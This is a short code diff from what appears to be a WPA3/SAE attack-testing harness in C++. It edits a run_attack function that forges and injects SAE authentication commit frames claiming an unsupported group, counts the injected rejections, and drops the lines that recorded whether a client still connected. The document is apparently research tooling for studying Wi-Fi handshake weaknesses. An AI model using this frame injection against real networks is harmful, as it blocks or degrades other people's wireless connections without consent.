@@ -31,15 +31,13 @@ void run_attack(RunStatus &rs) {
 			auth.auth_algorithm(dot11::AUTH_ALG_SAE);
 			auth.auth_seq_number(sae_defs::SAE_COMMIT_SEQ);
 			auth.status_code(sae_defs::STATUS_UNSUPPORTED_GROUP);
-			auth.inner_pdu(RawPDU(vector<uint8_t>{19, 0}));  // group_id=19 (P-256) LE
+			auth.inner_pdu(RawPDU(vector<uint8_t>{ sae_defs::SaeGroup::P256, 0}));  // group_id 19
 			RadioTap rt;
 			rt.inner_pdu(auth);
 			return rt.serialize();
 		});
 
 	log(LogLevel::INFO, "Attack ended, {} rejections injected", injections);
-	const bool client_connected = !get_time_logs(rs, "ap", "AP-STA-CONNECTED", visual::helper::get_run_window(rs)).empty();
-	rs.save_result({{"client_connected", client_connected}});
 }
 
 void stats_attack(const RunStatus &rs) {
